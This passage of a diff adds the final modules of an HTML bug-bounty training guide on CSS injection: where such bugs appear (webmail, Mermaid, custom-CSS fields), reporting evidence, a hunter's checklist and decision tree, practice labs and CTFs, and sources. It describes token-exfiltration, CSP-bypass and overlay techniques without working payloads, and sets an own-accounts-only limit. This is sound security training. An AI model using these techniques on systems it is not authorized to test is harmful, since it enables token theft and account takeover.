+  <p><code>expression()</code> (IE), <code>behavior:url(x.htc)</code> (IE), <code>-moz-binding</code> (removed from Firefox), <code>url(javascript:)</code> and Opera's <code>-o-link</code> are all <span class="chip dead">dead</span> in modern engines. The VRT rates IE-only XSS P5, and Avito #276747 (IE11-only) paid $0. The one exception is a Windows thick client that renders untrusted HTML through the old MSHTML <code>WebBrowser</code> control.</p>
+</section>
+
+<!-- ============================================================ 19 -->
+<section class="mod" id="a12">
+  <span class="eyebrow">body:has(.webmail, .mermaid, .markdown-body)</span>
+  <h2><span class="num">19</span>Where the bugs live</h2>
+  <p class="goal">Five product types produce CSS injection again and again. If your target has one, it goes on your test list.</p>
+
+  <h3>1. Webmail and anything that renders email</h3>
+  <p>This is the richest surface today. Roundcube alone shipped 8 CSS / remote-content CVEs in 2024–26, each closing a different blind spot: comments, <code>var()</code>, escapes, the legacy <code>background</code> attribute, two SVG-animate variants, an <code>@import</code> smuggle, and the style sanitizer. Zimbra's <code>@import</code>-stripping bug became stored XSS on CISA's exploited list. Heyes' 2026 paper hit Fastmail, Proton, Gmail, Outlook, Yahoo and AOL. The product's own promise ("remote images are blocked", "email can't escape its pane") is what makes a beacon or overlay a bug. Helpdesks (FreeScout) and notification emails (Open edX) count too.</p>
+
+  <h3>2. Diagram and markdown libraries</h3>
+  <p>One library bug ships into many products: Mermaid had four CSS CVEs, plus two more in YouTrack, which embeds it. On any target that renders diagrams, find the Mermaid version and <code>securityLevel</code>, then test <code>%%{init: {"themeCSS": …}}%%</code>, <code>fontFamily</code> and <code>classDef</code>. GitLab paid on this twice.</p>
+
+  <h3>3. Admin "custom CSS" features: privilege escalation, not self-XSS</h3>
+  <p>A custom-CSS field that a <em>higher</em> role views is privilege escalation. FreeScout: an agent's signature leaks an admin's CSRF token. Snipe-IT: one superuser steals another's. Splunk: a low-privilege dashboard author exfiltrates a higher-privilege viewer's data. Grav: an editor styles the admin's preview.</p>
+
+  <h3>4. Theme / skin parameters that build stylesheet paths</h3>
+  <p>Uber paid in 2016 for <code>theme=</code> + path traversal + open redirect → external CSS, and Acronis paid again in 2021 with <code>color_scheme</code>. Look for any stylesheet path built from input, add <code>../</code>, and look for an open redirect on the same origin.</p>
+
+  <h3>5. Incomplete fixes</h3>
+  <p>Mermaid (3 CVEs in one family), Grav (2 in a row), the Rails sanitizer (several rounds), FreeScout (an explicit incomplete fix), Roundcube (8). When a target patched a CSS bug, read the patch and test its neighbours.</p>
+
+  <p><b>Quick wins on any target:</b> DOMPurify at its defaults (keeps <code>&lt;style&gt;</code>), a meta-delivered CSP (nonce readable), Rails <code>csp_meta_tag</code>, React (controlled-input values are attributes).</p>
+</section>
+
+<!-- ============================================================ 20 -->
+<section class="mod" id="a13">
+  <span class="eyebrow">:is(video, collector-log, control-run) { required: true }</span>
+  <h2><span class="num">20</span>Proof &amp; report</h2>
+  <p class="goal">The strongest predictor of Medium+ in the data: the secret visibly arriving at your server, on video.</p>
+
+  <h3>Evidence standard</h3>
+  <ol>
+    <li><b>Two test accounts you own.</b> The attacker plants; the victim is a second account in a clean browser profile with the real CSP, no DevTools edits and no extensions. Stop at your own victim account's token: never pull another user's data.</li>
+    <li><b>Three runs:</b> a matching marker (fires), a non-matching marker (silent), and what CSP does if a directive applies.</li>
+    <li><b>The collector log</b> showing the rebuilt value, next to the value read from the victim's DOM.</li>
+    <li><b>The chained action</b> (CSRF replay, email change, admin creation) shown happening on video.</li>
+    <li><b>Replayable from zero:</b> exact payload, URL, the field where it's stored, browser and version.</li>
+  </ol>
+
+  <h3>Triager pushback → your counter</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>They say</th><th>You prevent it by</th></tr></thead>
+    <tbody>
+      <tr><td>"Content spoofing, not XSS" (Grammarly)</td><td>Never title it XSS. Title the impact: "CSS injection on X leaks the victim's CSRF token → CSRF on Y"</td></tr>
+      <tr><td>"Phishing needs social engineering → AC:High" (Shopify)</td><td>The framing rule in Module 16</td></tr>
+      <tr><td>"The victim must paste it" (Slack)</td><td>Find cross-user delivery (shared theme, a stored field another role views) before reporting</td></tr>
+      <tr><td>"CSP protects modern browsers"</td><td>Show the fetch arriving in a current browser, or switch channel (font, same-origin)</td></tr>
+      <tr><td>"No sensitive data on that page" (Acronis' earlier report)</td><td>DOM inventory: pick the page with tokens or PII that shares the stylesheet</td></tr>
+      <tr><td>"Old browser only" (Avito)</td><td>Don't report it</td></tr>
+      <tr><td>"Not eligible" (Shopify <code>*.shopify.com</code>, Nextcloud's Roundcube)</td><td>Read eligible types and assets <em>before</em> testing</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Read the policy line correctly</h3>
+  <p>Flat exclusions exist: FIS on Bugcrowd and Patchstack exclude CSS injection outright. Many programs use a template that excludes content spoofing <em>unless</em> there is "the ability to modify HTML/CSS" (ReadMe, HackenProof's default). On those, arbitrary CSS is the entry ticket, not the exclusion. It is still graded by what it reaches.</p>
+  <p>Before drafting, run <code>paidcheck.py</code> for the payout band, then the <code>ywh:triage</code> / <code>triage-validation</code> skills on the draft.</p>
+</section>
+
+<div class="partband" id="part3"><b>Part III · Practice</b><span>Run it on every target. Train until it's automatic.</span></div>
+
+<!-- ============================================================ 21 -->
+<section class="mod" id="p1">
+  <span class="eyebrow">input[type=checkbox]:checked + span { text-decoration: line-through }</span>
+  <h2><span class="num">21</span>Never-miss checklist</h2>
+  <p class="goal">Run this on every target. Ticks are saved in this browser only.</p>
+  <div class="progress"><div class="bar"><i id="pbar"></i></div><span id="ptext">0 / 0</span><button class="btn" id="preset" type="button">Reset</button></div>
+
+  <div class="check" id="checklist">
+    <h4>Recon</h4>
+    <label><input type="checkbox" id="c1"><span>Every parameter and stored field gets a canary; contexts recorded (<code>&lt;style&gt;</code>, <code>style=</code>, <code>url()</code>, string, stylesheet URL).</span></label>
+    <label><input type="checkbox" id="c2"><span>JS bundles grepped with the Module 10 list; every stylesheet-URL builder traced to its source.</span></label>
+    <label><input type="checkbox" id="c3"><span>Styling features listed: themes, colour pickers, custom CSS, markdown/BBCode, diagrams (Mermaid version + <code>securityLevel</code>), email/signatures, avatars and URL previews, SVG upload.</span></label>
+    <label><input type="checkbox" id="c4"><span>CSP captured (header <em>and</em> meta): <code>style-src(-elem/-attr)</code>, <code>img-src</code>, <code>font-src</code>, <code>default-src</code>. A strict script CSP is not style protection.</span></label>
+    <label><input type="checkbox" id="c5"><span>Sanitizer identified: DOMPurify defaults? sanitize-html <code>allowedStyles</code>? regexes?</span></label>
+    <h4>Confirm</h4>
+    <label><input type="checkbox" id="c6"><span>Harmless visual declaration applied and confirmed in Computed.</span></label>
+    <label><input type="checkbox" id="c7"><span>Breakout chosen from the context table; if filtered, the bypass catalogue worked through row by row.</span></label>
+    <label><input type="checkbox" id="c8"><span>Request to your own collector: matching fires, non-matching stays silent.</span></label>
+    <h4>Escalate (one of the four outcomes)</h4>
+    <label><input type="checkbox" id="c9"><span><b>Secret:</b> DOM inventory on this page and every page sharing the stylesheet (meta token, hidden inputs, <code>data-*</code>, <code>script[src]</code>, <code>href</code>, prefilled values, React inputs, meta nonce).</span></label>
+    <label><input type="checkbox" id="c10"><span><b>Channel:</b> <code>@import</code> chain / n-gram sheet / font / same-origin file, chosen against the CSP.</span></label>
+    <label><input type="checkbox" id="c11"><span><b>Click:</b> a state-changing control or script gadget on the page? Overlay, hotwire or hide-all-but-one tried.</span></label>
+    <label><input type="checkbox" id="c12"><span><b>Forgery:</b> can another user be shown a false name, number, badge or warning at a decision point?</span></label>
+    <label><input type="checkbox" id="c13"><span><b>Script:</b> <code>&lt;/style&gt;</code> breakout, <code>style</code> + SVG/MathML, preprocessor, colour → attribute, nonce/blob leak.</span></label>
+    <label><input type="checkbox" id="c14"><span><b>Privilege direction:</b> does a lower role's CSS render for a higher role?</span></label>
+    <h4>Report</h4>
+    <label><input type="checkbox" id="c15"><span>Two own accounts, clean victim browser, video, collector log, control runs, browser version.</span></label>
+    <label><input type="checkbox" id="c16"><span>Asset and vulnerability type eligible; title states the impact, not "XSS"; no "phishing" wording.</span></label>
+  </div>
+
+  <h3>Decision tree</h3>
+  <pre class="mermaid">%%{init: {"theme":"neutral"}}%%
+flowchart TD
+  A[Input parsed as CSS?] -->|no| Z[Not this class]
+  A -->|yes| B{Which surface?}
+  B -->|style attribute| C[One element: overlay, beacon, quote breakout?]
+  B -->|style block or sheet| D{Secrets in the DOM?}
+  B -->|stylesheet URL| E[Point it at your sheet: traversal, open redirect, contains-allowlist]
+  E --> D
+  C --> H
+  D -->|yes| F{Does CSP let a request out?}
+  D -->|no| H{State-changing control or gadget?}
+  F -->|img or font allowed| G[Attribute exfil: chain or n-gram, then replay the token]
+  F -->|only self| S[Same-origin import or font channel]
+  F -->|nothing| H
+  S --> G
+  H -->|yes| I[Click-delivery overlay or hotwire, then show the action]
+  H -->|no| J{Forge a trust-critical display?}
+  J -->|yes| K[Content forgery for another user]
+  J -->|no| L[Try script: close style, svg/math + style, preprocessor]
+  L -->|fails| P5[P5: report only if the program pays for HTML/CSS control]</pre>
+</section>
+
+<!-- ============================================================ 22 -->
+<section class="mod" id="p2">
+  <span class="eyebrow">.lab:nth-of-type(n) { order: n }</span>
+  <h2><span class="num">22</span>Practice path</h2>
+  <p class="goal">In order. You run every step. Bring results back and we go through them.</p>
+
+  <h3>Stage 0: the playground (Module 07)</h3>
+  <p>If you can explain every result of the eight playground steps, move on.</p>
+
+  <h3>Stage 1: your KB lab (already on your machine)</h3>
+  <div class="code"><span class="cap">terminal</span><pre>cd ~/kb/ref/client-side
+python3 labs/css_csp_lab.py --target-port 8772 --attacker-port 8773</pre></div>
+  <p>The URL builder and six modes (<code>allow</code>, non-matching, <code>style_block</code>, <code>image_block</code>, <code>multi_block</code>, <code>report_only</code>) are in <code>~/kb/ref/client-side/labs/EXERCISES.md</code> under "CSS injection and CSP gates". Goal: for each mode, say <em>which</em> directive stopped what, using the Module 17 drawing.</p>
+
+  <h3>Stage 2: hosted labs</h3>
+  <ul>
+    <li>PortSwigger: <a href="https://portswigger.net/web-security/clickjacking/lab-basic-csrf-protected">Basic clickjacking with CSRF token protection</a>; <a href="https://portswigger.net/web-security/cross-site-scripting/content-security-policy/lab-csp-bypass">Reflected XSS protected by CSP, with CSP bypass</a>; <a href="https://portswigger.net/web-security/cross-site-scripting/content-security-policy/lab-very-strict-csp-with-dangling-markup-attack">very strict CSP with dangling markup</a>.</li>
+    <li>Self-host <a href="https://github.com/PortSwigger/css-exfiltration">PortSwigger/css-exfiltration</a>: one PoC per technique.</li>
+  </ul>
+
+  <h3>Stage 3: CTF challenges (suggested order)</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>#</th><th>Challenge</th><th>Teaches</th><th>Write-up</th></tr></thead>
+    <tbody>
+      <tr><td>1</td><td>corCTF 2022 · modernblog</td><td>Attribute selectors + DOM clobbering</td><td><a href="https://blog.huli.tw/2022/08/21/en/corctf-2022-modern-blog-writeup/">Huli</a></td></tr>
+      <tr><td>2</td><td>0CTF 2023 · newdiary</td><td>One-shot <code>*=</code> fragment leak under CSP</td><td><a href="https://waituck.sg/2023/12/11/0ctf-2023-newdiary-writeup.html">waituck</a> · <a href="https://blog.huli.tw/2023/12/11/en/0ctf-2023-writeup/">Huli</a></td></tr>
+      <tr><td>3</td><td>SECCON 2023 Finals · DOMLeakify</td><td>Style-attribute-only injection</td><td><a href="https://blog.arkark.dev/2023/12/28/seccon-finals/#web-domleakify">arkark</a></td></tr>
+      <tr><td>4</td><td>Google CTF 2024 · IN-THE-SHADOWS</td><td>Re-serialization smuggles <code>@import</code></td><td><a href="https://blog.huli.tw/2024/06/28/en/google-ctf-2024-writeup/">Huli</a></td></tr>
+      <tr><td>5</td><td>ASIS Quals 2025 · pure-leak</td><td>Quirks mode loads HTML as CSS</td><td><a href="https://blog.arkark.dev/2025/09/08/asisctf-quals">arkark</a></td></tr>
+      <tr><td>6</td><td>Hack.lu 2024 · Bench Press</td><td>Text-node leak, no fonts, no <code>@import</code></td><td><a href="https://blog.pspaul.de/posts/bench-press-leaking-text-nodes-with-css/">pspaul</a></td></tr>
+      <tr><td>7</td><td>DiceCTF 2024 · another-csp</td><td>No network: crash/timing oracle</td><td><a href="https://blog.huli.tw/2024/02/12/en/dicectf-2024-writeup/">Huli</a></td></tr>
+      <tr><td>8</td><td>x3CTF · blogdog</td><td><code>img-src 'none'</code> + strict DOMPurify</td><td><a href="https://jorianwoltjer.com/blog/p/ctf/x3ctf-blogdog-new-css-injection-xs-leak">Jorian Woltjer</a></td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Stage 4: reproduce real CVEs on your own install</h3>
+  <p>The best rehearsal for real targets: install the vulnerable version locally, find the bug from the advisory alone, then read the fix.</p>
+  <ul>
+    <li><b>Roundcube 1.6.7</b>, CVE-2024-42010 (<code>@import</code> past a stripped-copy check).</li>
+    <li><b>Mermaid 11.14.0</b>, CVE-2026-41159 (<code>:not(&amp;)</code> scope escape) and CVE-2026-41148 (<code>classDef</code>).</li>
+    <li><b>Mistune 3.2.0</b>, CVE-2026-44899 (prefix-only regex on image size).</li>
+    <li><b>FreeScout 1.8.212</b>, CVE-2026-40497 (signature <code>&lt;style&gt;</code> → admin CSRF token).</li>
+    <li><b>HedgeDoc 1.x</b>, <code>&lt;style&gt;</code> allowed by design (issue #587).</li>
+  </ul>
+
+  <h3>Stage 5: the three papers that define 2026</h3>
+  <ol>
+    <li>Heyes, <a href="https://portswigger.net/research/css-the-bomb-inside-your-inbox">CSS: the bomb inside your inbox</a> (2026): sanitizer differentials, hotwiring, the select keylogger.</li>
+    <li>Craig, <a href="https://portswigger.net/research/smashing-the-token-limit">Smashing the token limit</a> (2026): single-sheet token leaks.</li>
+    <li>Heyes, <a href="https://portswigger.net/research/blind-css-exfiltration">Blind CSS Exfiltration</a> (2023): the <code>:has()</code> playbook.</li>
+  </ol>
+</section>
+
+<!-- ============================================================ sources -->
+<section class="mod" id="src">
+  <span class="eyebrow">@layer sources;</span>
+  <h2>Sources</h2>
+  <p>Full research notes, with a URL on every claim and anything uncertain marked UNVERIFIED, are in <code>~/learning/css-injection/research/</code>: <code>A1_exfil_techniques.md</code>, <code>A2_textleak_ui_bypass.md</code>, <code>B_reports.md</code>, <code>C_cves_sanitizers.md</code>.</p>
+  <h4>Primary research</h4>
+  <ul class="src-list">
+    <li>Mike Gualtieri, <a href="https://www.mike-gualtieri.com/posts/stealing-data-with-css-attack-and-defense">Stealing Data With CSS: Attack and Defense</a> (2018)</li>
+    <li>Masato Kinugawa, <a href="https://mksben.l0.cm/2015/10/css-based-attack-abusing-unicode-range.html">CSS based attack: abusing unicode-range</a> (2015); <a href="https://mksben.l0.cm/2021/11/css-exfiltration-svg-font.html">CSS + SVG font</a> (2021)</li>
+    <li>Michał Bentkowski, <a href="https://sekurak.pl/wykradanie-danych-w-swietnym-stylu-czyli-jak-wykorzystac-css-y-do-atakow-na-webaplikacje/">Wykradanie danych w świetnym stylu</a> (2017); <a href="https://web.archive.org/web/2024/https://research.securitum.com/css-data-exfiltration-in-firefox-via-single-injection-point/">Firefox single injection point</a> (2020)</li>
+    <li>Pepe Vila, <a href="https://vwzq.net/slides/2019-s3_css_injection_attacks.pdf">CSS Injection Attacks</a> (2019) · d0nut, <a href="https://d0nut.medium.com/better-exfiltration-via-html-injection-31c72a2dae8b">Better Exfiltration via HTML Injection</a> + <a href="https://github.com/d0nutptr/sic">sic</a> (2019)</li>
+    <li>Gareth Heyes / PortSwigger: <a href="https://portswigger.net/research/blind-css-exfiltration">Blind CSS Exfiltration</a> (2023), <a href="https://portswigger.net/research/inline-style-exfiltration">Inline Style Exfiltration</a> (2025), <a href="https://portswigger.net/research/css-the-bomb-inside-your-inbox">CSS: the bomb inside your inbox</a> (2026)</li>
+    <li>Alex Craig / PortSwigger, <a href="https://portswigger.net/research/smashing-the-token-limit">Smashing the token limit</a> (2026)</li>
+    <li>Dragos Albastroiu, <a href="https://adragos.ro/fontleak/">fontleak</a> (2025) · Paul Gerste, <a href="https://blog.pspaul.de/posts/bench-press-leaking-text-nodes-with-css/">Bench Press</a> (2024) · Trampert et al., <a href="https://misc0110.net/files/stylemail_ccs25.pdf">Styled to Steal</a> (CCS 2025)</li>
+    <li>Specs: <a href="https://drafts.csswg.org/css-values-5/#attr-security">CSS Values 5 attr() security</a> · <a href="https://www.w3.org/TR/css-syntax-3/">CSS Syntax 3</a> · <a href="https://html.spec.whatwg.org/multipage/urls-and-fetching.html#nonce-attributes">HTML nonce attributes</a> · <a href="https://w3c.github.io/webappsec-csp/">CSP3</a></li>
+    <li>Round-ups: <a href="https://book.jorianwoltjer.com/web/client-side/css-injection">Jorian Woltjer's notes</a> · <a href="https://xsleaks.dev/docs/attacks/css-injection/">XS-Leaks wiki</a> · <a href="https://x-c3ll.github.io/posts/CSS-Injection-Primitives/">X-C3LL, CSS Injection Primitives</a> (2019)</li>
+  </ul>
+  <h4>Disclosed reports referenced</h4>
+  <p class="src-list">HackerOne #315865, #500436, #587727, #679969, #1245165, #1888351, #3443563, #3590583, #3590586, #601192, #1087122, #1533976, #1409788, #1401268, #1031613, #1379645, #783993, #276747, #125791, #858874, #46072, #199779, #1665658, #3679471; GitLab issues #337181, #347523; Voorivex, dsonbacker, dani3l write-ups. Payout sources (page, JSON, corpus catalog, third-party scrape or blog) are recorded per row in <code>B_reports.md</code>.</p>
+  <h4>Platform stance</h4>
+  <p class="src-list"><a href="https://github.com/bugcrowd/vulnerability-rating-taxonomy">Bugcrowd VRT</a> · <a href="https://kb.intigriti.com/en/articles/10335710-intigriti-triage-standards">Intigriti triage standards</a> · <a href="https://bughunters.google.com/learn/invalid-reports/invalid-attack-scenarios/5748155129528320/limited-content-reflection-or-content-spoofing">Google VRP: content spoofing</a></p>
+  <footer>Version 2, 2026-11-08: adds Part I (CSS from zero) and 21 drawings. Built from four research passes over primary sources, the HackerOne disclosure corpus, the GitHub Advisory Database and NVD, plus your KB (<code>client-side/skills/css-injection</code>). Browser-status chips reflect Chromium 154, Chrome 152 and Firefox 157 unless noted; Safari was not tested.</footer>
+</section>
+</main>
+</div>
+
+<script>
+(function(){
+  document.querySelectorAll('.code').forEach(function(box){
+    var pre = box.querySelector('pre'); if(!pre) return;
+    var b = document.createElement('button'); b.type='button'; b.className='copy'; b.textContent='Copy';
+    b.addEventListener('click', function(){
+      var t = pre.innerText;
+      var done = function(){ b.textContent='Copied'; setTimeout(function(){ b.textContent='Copy'; }, 1400); };
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(t).then(done, function(){ selectText(pre); });
+      } else { selectText(pre); }
+    });
+    box.appendChild(b);
+  });
+  function selectText(el){ var r=document.createRange(); r.selectNodeContents(el); var s=window.getSelection(); s.removeAllRanges(); s.addRange(r); }
+
+  var KEY='cssfm-checklist-v1', state={};
+  try { state = JSON.parse(localStorage.getItem(KEY)||'{}') || {}; } catch(e) { state = {}; }
+  var boxes = Array.prototype.slice.call(document.querySelectorAll('#checklist input[type=checkbox]'));
+  function render(){
+    var n = boxes.filter(function(x){return x.checked;}).length;
+    document.getElementById('ptext').textContent = n + ' / ' + boxes.length;
+    document.getElementById('pbar').style.width = (boxes.length ? (100*n/boxes.length) : 0) + '%';
+  }
+  boxes.forEach(function(x){
+    if (state[x.id]) x.checked = true;
+    x.addEventListener('change', function(){
+      state[x.id] = x.checked;
+      try { localStorage.setItem(KEY, JSON.stringify(state)); } catch(e) {}
+      render();
+    });
+  });
+  document.getElementById('preset').addEventListener('click', function(){
+    boxes.forEach(function(x){ x.checked=false; }); state={};
+    try { localStorage.removeItem(KEY); } catch(e) {}
+    render();
+  });
+  render();
+
+  var d = document.getElementById('tocd');
+  if (window.matchMedia && window.matchMedia('(max-width: 960px)').matches) d.removeAttribute('open');
+  var links = {};
+  document.querySelectorAll('nav.toc a').forEach(function(a){ links[a.getAttribute('href').slice(1)] = a; });
+  if ('IntersectionObserver' in window) {
+    var io = new IntersectionObserver(function(entries){
+      entries.forEach(function(en){
+        if (en.isIntersecting) {
+          Object.keys(links).forEach(function(k){ links[k].classList.remove('active'); });
+          var a = links[en.target.id]; if (a) a.classList.add('active');
+        }
+      });
+    }, {rootMargin:'-20% 0px -70% 0px'});
+    document.querySelectorAll('section.mod').forEach(function(s){ io.observe(s); });
+  }
+})();
+</script>
